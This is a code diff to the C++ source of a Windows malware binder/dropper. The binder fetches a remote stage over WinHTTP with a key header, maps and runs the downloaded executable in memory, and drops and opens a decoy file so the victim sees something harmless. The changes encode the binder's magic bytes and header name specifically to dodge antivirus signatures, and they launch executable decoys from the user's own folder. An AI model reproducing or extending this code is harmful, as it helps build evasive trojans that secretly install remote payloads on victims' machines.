@@ -63,6 +63,15 @@ struct BinderMeta {
 };
 #pragma pack(pop)
 
+// The overlay magic and the pull header name are stored encoded: a plain
+// "BINDBIND"/"X-RBH-Key" in the image is a free signature for scanners.
+// Magic is the raw overlay bytes ("BINDBIND" ^ 0x5A) - compare directly.
+static const BYTE kMetaMagic[] = { 0x18, 0x13, 0x14, 0x1E, 0x18, 0x13, 0x14, 0x1E };
+static const BYTE kHeaderName[] = {
+    0x8F,0x36,0x32,0x34,0x56,0x33,0x44,0x31,0x49,0x30,0x64,0x06,0x81,0x05,0x99,0x03,
+    0xAC,0x02,0x6B,0x00,0x50,0x37,
+};
+
 static const SIZE_T META_SIZE = 560;
 // Decoy ceiling â€” matches the panel's 64 MB upload cap; a corrupted or
 // hostile meta must never turn into an oversized allocation.
@@ -85,7 +94,7 @@ static bool ReadOverlay(HANDLE file, BinderMeta& meta, std::vector<BYTE>& decoy)
 
     // Fail closed: the decoy must sit strictly inside the file, before the
     // meta block, within the size cap.
-    if (std::memcmp(meta.magic, "BINDBIND", 8) != 0) return false;
+    if (std::memcmp(meta.magic, kMetaMagic, 8) != 0) return false;
     if (meta.decoySize == 0 || meta.decoySize > MAX_DECOY_BYTES) return false;
     if (meta.decoyOffset > static_cast<ULONGLONG>(fileSize.QuadPart) - META_SIZE) return false;
     if (meta.decoyOffset + meta.decoySize > static_cast<ULONGLONG>(fileSize.QuadPart) - META_SIZE) return false;
@@ -148,7 +157,9 @@ static bool DownloadStage1(ByteVec& out) {
     if (!hRequest) { WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession); return false; }
 
     wchar_t header[128] = {0};
-    if (swprintf_s(header, 128, L"X-RBH-Key: %s", key) <= 0) {
+    wchar_t headerName[32] = {0};
+    binder::streamDecodeWide(kHeaderName, sizeof(kHeaderName), headerName, 32);
+    if (!headerName[0] || swprintf_s(header, 128, L"%s%s", headerName, key) <= 0) {
         WinHttpCloseHandle(hRequest); WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession);
         return false;
     }
@@ -389,16 +400,28 @@ static bool MapAndRun(const ByteVec& stagePe, BinderStageContext* ctx) {
 // ---------------------------------------------------------------------------
 
 static void OpenDecoy(const std::vector<BYTE>& decoy, const BinderMeta& meta,
-                      WCHAR* decoyPath, size_t decoyPathChars) {
-    WCHAR temp[MAX_PATH] = {0};
-    GetTempPathW(MAX_PATH, temp);
+                      const WCHAR* selfDir, WCHAR* decoyPath, size_t decoyPathChars) {
     const wchar_t* base = meta.decoyName;
     for (const wchar_t* p = base; *p; ++p)
         if (*p == L'\\' || *p == L'/') base = p + 1;
-    if (*base) swprintf_s(decoyPath, decoyPathChars, L"%s%s", temp, base);
-    else       swprintf_s(decoyPath, decoyPathChars, L"%sbinder_decoy.bin", temp);
+    if (!*base) base = L"binder_decoy.bin";
 
-    HANDLE dFile = CreateFileW(decoyPath, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    // Run next to the binder, not in %TEMP%: a decoy with sibling files or
+    // DLLs resolves them against the directory the user actually placed it
+    // in. %TEMP% only when that directory is not writable (Program Files,
+    // read-only media).
+    WCHAR target[MAX_PATH] = {0};
+    HANDLE dFile = INVALID_HANDLE_VALUE;
+    if (selfDir[0]) {
+        swprintf_s(target, MAX_PATH, L"%s%s", selfDir, base);
+        dFile = CreateFileW(target, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    }
+    if (dFile == INVALID_HANDLE_VALUE) {
+        WCHAR temp[MAX_PATH] = {0};
+        GetTempPathW(MAX_PATH, temp);
+        if (swprintf_s(target, MAX_PATH, L"%s%s", temp, base) <= 0) { decoyPath[0] = L'\0'; return; }
+        dFile = CreateFileW(target, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    }
     if (dFile == INVALID_HANDLE_VALUE) { decoyPath[0] = L'\0'; return; }
     DWORD written = 0;
     WriteFile(dFile, decoy.data(), static_cast<DWORD>(decoy.size()), &written, NULL);
@@ -408,7 +431,27 @@ static void OpenDecoy(const std::vector<BYTE>& decoy, const BinderMeta& meta,
         decoyPath[0] = L'\0';
         return;
     }
-    ShellExecuteW(NULL, L"open", decoyPath, NULL, NULL, SW_SHOWNORMAL);
+    swprintf_s(decoyPath, decoyPathChars, L"%s", target);
+
+    // Executable decoys launch directly (the shell verb on an exe is a
+    // second process hop for nothing); documents go through their
+    // association. Both get the placement directory as cwd.
+    const wchar_t* ext = wcsrchr(base, L'.');
+    const bool isExe = ext && (_wcsicmp(ext, L".exe") == 0 || _wcsicmp(ext, L".scr") == 0);
+    if (isExe) {
+        WCHAR cmd[MAX_PATH + 8] = {0};
+        if (swprintf_s(cmd, MAX_PATH + 8, L"\"%s\"", target) > 0) {
+            STARTUPINFOW si = {};
+            si.cb = sizeof(si);
+            PROCESS_INFORMATION pi = {};
+            if (CreateProcessW(NULL, cmd, NULL, NULL, FALSE, 0, NULL, selfDir, &si, &pi)) {
+                CloseHandle(pi.hThread);
+                CloseHandle(pi.hProcess);
+            }
+        }
+    } else {
+        ShellExecuteW(NULL, L"open", target, NULL, selfDir, SW_SHOWNORMAL);
+    }
 }
 
 // ---------------------------------------------------------------------------
@@ -455,9 +498,13 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
     // entry calls ExitProcess on completion, killing this thread before the
     // old post-run cleanup ever fires. Jar mode has no overlay: the mod jar
     // itself is the decoy and nothing is dropped.
+    WCHAR selfDir[MAX_PATH] = {0};
+    wcsncpy_s(selfDir, selfPath, _TRUNCATE);
+    if (WCHAR* slash = wcsrchr(selfDir, L'\\')) slash[1] = L'\0';
+
     WCHAR decoyPath[MAX_PATH] = {0};
     if (haveOverlay) {
-        OpenDecoy(decoy, meta, decoyPath, MAX_PATH);
+        OpenDecoy(decoy, meta, selfDir, decoyPath, MAX_PATH);
         if (decoyPath[0]) {
             // Give the shell association time to spawn before dropping the file.
             Sleep(2000);
